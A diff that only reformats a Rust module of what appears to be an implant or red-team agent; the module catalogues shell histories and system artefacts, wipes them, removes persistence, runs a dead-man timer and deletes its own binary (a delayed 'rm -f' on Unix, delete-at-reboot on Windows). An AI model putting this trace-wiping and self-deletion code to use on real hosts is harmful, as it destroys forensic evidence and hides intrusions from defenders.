@@ -143,12 +143,24 @@ pub fn catalogue() -> Vec<Artefact> {
         ("history.bash", "the history of bash", "$HOME/.bash_history"),
         ("history.zsh", "the history of zsh", "$HOME/.zsh_history"),
         ("history.sh", "the history of sh", "$HOME/.sh_history"),
-        ("history.python", "the history of python", "$HOME/.python_history"),
+        (
+            "history.python",
+            "the history of python",
+            "$HOME/.python_history",
+        ),
         ("history.psql", "the history of psql", "$HOME/.psql_history"),
-        ("history.mysql", "the history of mysql", "$HOME/.mysql_history"),
+        (
+            "history.mysql",
+            "the history of mysql",
+            "$HOME/.mysql_history",
+        ),
         ("history.less", "the history of less", "$HOME/.lesshst"),
         ("history.vim", "the history of vim", "$HOME/.viminfo"),
-        ("history.node", "the history of node", "$HOME/.node_repl_history"),
+        (
+            "history.node",
+            "the history of node",
+            "$HOME/.node_repl_history",
+        ),
         ("history.wget", "the hosts of wget", "$HOME/.wget-hsts"),
     ] {
         out.push(Artefact {
@@ -346,7 +358,8 @@ pub fn catalogue() -> Vec<Artefact> {
         family: "system",
         platform: "windows",
         path: "$J",
-        note: "the journal of the changes of the disk; only a tool that reads the disk can reach it",
+        note:
+            "the journal of the changes of the disk; only a tool that reads the disk can reach it",
     });
     out.push(Artefact {
         id: "limit.amcache",
@@ -373,7 +386,8 @@ pub fn catalogue() -> Vec<Artefact> {
         family: "system",
         platform: "any",
         path: "free space",
-        note: "the content of a deleted file lives in the free blocks until the disk is written over",
+        note:
+            "the content of a deleted file lives in the free blocks until the disk is written over",
     });
 
     out.truncate(CATALOGUE_MAX);
@@ -592,7 +606,10 @@ pub fn wipe(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, V
                         }
                         Err(e) => {
                             failed += 1;
-                            lines.push(format!("  {}: could not remove {}: {}", finding.id, item, e));
+                            lines.push(format!(
+                                "  {}: could not remove {}: {}",
+                                finding.id, item, e
+                            ));
                         }
                     }
                 }
@@ -619,7 +636,10 @@ pub fn wipe(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, V
                     }
                     Err(e) => {
                         failed += 1;
-                        lines.push(format!("  {}: could not remove {}: {}", finding.id, finding.path, e));
+                        lines.push(format!(
+                            "  {}: could not remove {}: {}",
+                            finding.id, finding.path, e
+                        ));
                     }
                 }
             }
@@ -639,7 +659,10 @@ pub fn wipe(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, V
                     }
                     Err(e) => {
                         failed += 1;
-                        lines.push(format!("  {}: could not remove {}: {}", finding.id, finding.path, e));
+                        lines.push(format!(
+                            "  {}: could not remove {}: {}",
+                            finding.id, finding.path, e
+                        ));
                     }
                 }
             }
@@ -658,7 +681,10 @@ pub fn wipe(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, V
         text.push('\n');
     }
     let left = survey(ctx);
-    let remaining: Vec<&Finding> = left.iter().filter(|f| f.present && f.kind != "limit").collect();
+    let remaining: Vec<&Finding> = left
+        .iter()
+        .filter(|f| f.present && f.kind != "limit")
+        .collect();
     text.push_str(&format!(
         "wipe.run: {} artefacts of the engagement are still on this host\n",
         remaining.len()
@@ -677,7 +703,10 @@ pub fn wipe(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, V
 }
 
 /// Look at the machine after the wipe and say what is left.
-pub fn verify(ctx: &Context, _args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+pub fn verify(
+    ctx: &Context,
+    _args: &Value,
+) -> Result<(String, Vec<(&'static str, Value)>), String> {
     let findings = survey(ctx);
     let mut text = String::new();
     let left: Vec<&Finding> = findings.iter().filter(|f| f.present).collect();
@@ -689,7 +718,10 @@ pub fn verify(ctx: &Context, _args: &Value) -> Result<(String, Vec<(&'static str
         limits.len()
     ));
     for finding in &removable {
-        text.push_str(&format!("  {:<22} {:<10} {}\n", finding.id, finding.kind, finding.path));
+        text.push_str(&format!(
+            "  {:<22} {:<10} {}\n",
+            finding.id, finding.kind, finding.path
+        ));
     }
     for finding in &limits {
         text.push_str(&format!("  {:<22} {}\n", finding.id, finding.note));
@@ -714,14 +746,19 @@ pub fn verify(ctx: &Context, _args: &Value) -> Result<(String, Vec<(&'static str
 /// persistence entries, the process, the journal and the network of the
 /// implant.  It is the list the operator needs before the wipe, and the
 /// list the analyst needs after it.
-pub fn surface(ctx: &Context, _args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+pub fn surface(
+    ctx: &Context,
+    _args: &Value,
+) -> Result<(String, Vec<(&'static str, Value)>), String> {
     let findings = survey(ctx);
     let mut text = survey_report(&findings);
     text.push_str("forensics.report: the persistence of the implant\n");
     let entries = match crate::persist::list(&Value::Null) {
         Ok(report) => report.entries,
         Err(e) => {
-            text.push_str(&format!("forensics.report: the entries could not be read: {e}\n"));
+            text.push_str(&format!(
+                "forensics.report: the entries could not be read: {e}\n"
+            ));
             Vec::new()
         }
     };
@@ -756,8 +793,14 @@ pub fn surface(ctx: &Context, _args: &Value) -> Result<(String, Vec<(&'static st
         journal_size
     ));
     let extra = vec![
-        ("forensics_artifacts", upk::u(findings.iter().filter(|f| f.present).count() as u64)),
-        ("forensics_bytes", upk::u(findings.iter().map(|f| f.size).sum())),
+        (
+            "forensics_artifacts",
+            upk::u(findings.iter().filter(|f| f.present).count() as u64),
+        ),
+        (
+            "forensics_bytes",
+            upk::u(findings.iter().map(|f| f.size).sum()),
+        ),
         ("forensics_persist", upk::u(entries.len() as u64)),
         ("forensics_journal", upk::u(journal_items.len() as u64)),
         ("forensics_pid", upk::u(pid as u64)),
@@ -788,11 +831,7 @@ pub fn journal(event: &str, detail: &str) {
         detail.replace('|', "/").replace('\n', " ")
     );
     use std::io::Write;
-    if let Ok(mut file) = fs::OpenOptions::new()
-        .create(true)
-        .append(true)
-        .open(&path)
-    {
+    if let Ok(mut file) = fs::OpenOptions::new().create(true).append(true).open(&path) {
         let _ = file.write_all(line.as_bytes());
     }
 }
@@ -852,14 +891,19 @@ fn journal_items() -> Vec<(u128, String, String)> {
 }
 
 /// The timeline of the engagement on this host.
-pub fn timeline(_ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+pub fn timeline(
+    _ctx: &Context,
+    args: &Value,
+) -> Result<(String, Vec<(&'static str, Value)>), String> {
     let mut text = String::new();
     // The operator may turn the journal on or off before reading it.
     let wanted = args.str_or("journal", "");
     if wanted == "on" || wanted == "off" {
         match journal_set(wanted == "on") {
             Ok(note) => text.push_str(&format!("forensics.timeline: {note}\n")),
-            Err(e) => text.push_str(&format!("forensics.timeline: the journal did not change: {e}\n")),
+            Err(e) => text.push_str(&format!(
+                "forensics.timeline: the journal did not change: {e}\n"
+            )),
         }
     }
     let items = journal_items();
@@ -872,7 +916,12 @@ pub fn timeline(_ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static s
         if journal_enabled() { "on" } else { "off" }
     ));
     for (at, event, detail) in &items {
-        text.push_str(&format!("  {}  {:<22} {}\n", format_time(*at), event, detail));
+        text.push_str(&format!(
+            "  {}  {:<22} {}\n",
+            format_time(*at),
+            event,
+            detail
+        ));
     }
     if items.is_empty() {
         text.push_str("forensics.timeline: the journal is empty: the implant wrote nothing\n");
@@ -891,7 +940,10 @@ pub fn timeline(_ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static s
 /// deletion is scheduled for the next boot; on the other platforms the
 /// file goes away a moment after the process ends.  The state and the
 /// journal go with it.
-pub fn self_destruct(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+pub fn self_destruct(
+    ctx: &Context,
+    args: &Value,
+) -> Result<(String, Vec<(&'static str, Value)>), String> {
     let mut text = String::new();
     let mut removed = 0u64;
     let mut bytes = 0u64;
@@ -920,7 +972,9 @@ pub fn self_destruct(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'stat
                     text.push_str(&format!("wipe.self: {note}\n"));
                     removed += 1;
                 }
-                Err(e) => text.push_str(&format!("wipe.self: the binary could not be removed: {e}\n")),
+                Err(e) => text.push_str(&format!(
+                    "wipe.self: the binary could not be removed: {e}\n"
+                )),
             }
             text.push_str(&format!("wipe.self: the binary is {path}\n"));
         }
@@ -942,7 +996,10 @@ pub fn self_destruct(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'stat
 /// The order matters: the watchers first (they would write into the
 /// state that is about to go), then the persistence, then the traces,
 /// then the binary, and the report of the verification at the end.
-pub fn decommission(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
+pub fn decommission(
+    ctx: &Context,
+    args: &Value,
+) -> Result<(String, Vec<(&'static str, Value)>), String> {
     let mut text = String::new();
     // ---- the watchers -------------------------------------------------
     crate::senses::stop_watcher();
@@ -955,7 +1012,9 @@ pub fn decommission(ctx: &Context, args: &Value) -> Result<(String, Vec<(&'stati
                 report.text
             ));
         }
-        Err(e) => text.push_str(&format!("decommission: the persistence could not be removed: {e}\n")),
+        Err(e) => text.push_str(&format!(
+            "decommission: the persistence could not be removed: {e}\n"
+        )),
     }
     // ---- the traces ------------------------------------------------------
     let (wiped, extra) = wipe(ctx, &Value::Null)?;
@@ -1068,7 +1127,11 @@ pub fn deadman_status(
 ) -> Result<(String, Vec<(&'static str, Value)>), String> {
     match deadman_state() {
         Some((deadline, minutes)) => {
-            let left = if now_millis() >= deadline { 0 } else { deadline - now_millis() };
+            let left = if now_millis() >= deadline {
+                0
+            } else {
+                deadline - now_millis()
+            };
             let deadline_s: u64 = (deadline / 1000) as u64;
             let left_u64: u64 = left as u64;
             Ok((
@@ -1134,8 +1197,13 @@ fn deadman_state() -> Option<(u128, u64)> {
 fn selected(args: &Value) -> Vec<String> {
     let asked = args.str_list("what");
     if asked.is_empty() {
-        return vec!["state".to_string(), "history".to_string(), "recent".to_string(),
-                    "cache".to_string(), "log".to_string()];
+        return vec![
+            "state".to_string(),
+            "history".to_string(),
+            "recent".to_string(),
+            "cache".to_string(),
+            "log".to_string(),
+        ];
     }
     let mut out: Vec<String> = Vec::new();
     for item in asked {
@@ -1407,14 +1475,25 @@ fn civil_from_days(days: i64) -> (i64, u32, u32) {
 #[cfg(windows)]
 fn schedule_deletion(path: &Path) -> Result<String, String> {
     use std::os::windows::ffi::OsStrExt;
-    let wide: Vec<u16> = path.as_os_str().encode_wide().chain(std::iter::once(0)).collect();
+    let wide: Vec<u16> = path
+        .as_os_str()
+        .encode_wide()
+        .chain(std::iter::once(0))
+        .collect();
     unsafe {
-        let ok = win32::MoveFileExW(wide.as_ptr(), std::ptr::null(), win32::MOVEFILE_DELAY_UNTIL_REBOOT);
+        let ok = win32::MoveFileExW(
+            wide.as_ptr(),
+            std::ptr::null(),
+            win32::MOVEFILE_DELAY_UNTIL_REBOOT,
+        );
         if ok == 0 {
             return Err("the deletion at the reboot was refused: the rights of the administrator are needed".to_string());
         }
     }
-    Ok("the binary is deleted at the next reboot: a running file cannot be removed on windows".to_string())
+    Ok(
+        "the binary is deleted at the next reboot: a running file cannot be removed on windows"
+            .to_string(),
+    )
 }
 
 /// The deletion of the binary, in the way of the platform.
@@ -1426,7 +1505,10 @@ fn schedule_deletion(path: &Path) -> Result<String, String> {
 fn schedule_deletion(path: &Path) -> Result<String, String> {
     use std::process::{Command, Stdio};
     let target = path.to_string_lossy().to_string();
-    let command = format!("(sleep 2; rm -f '{}') >/dev/null 2>&1 &", target.replace('\'', "'\\''"));
+    let command = format!(
+        "(sleep 2; rm -f '{}') >/dev/null 2>&1 &",
+        target.replace('\'', "'\\''")
+    );
     Command::new("/bin/sh")
         .arg("-c")
         .arg(&command)
@@ -1446,11 +1528,7 @@ mod win32 {
 
     #[link(name = "kernel32")]
     extern "system" {
-        pub fn MoveFileExW(
-            existing: *const u16,
-            new: *const u16,
-            flags: DWORD,
-        ) -> BOOL;
+        pub fn MoveFileExW(existing: *const u16, new: *const u16, flags: DWORD) -> BOOL;
     }
 
     pub const MOVEFILE_DELAY_UNTIL_REBOOT: DWORD = 0x4;
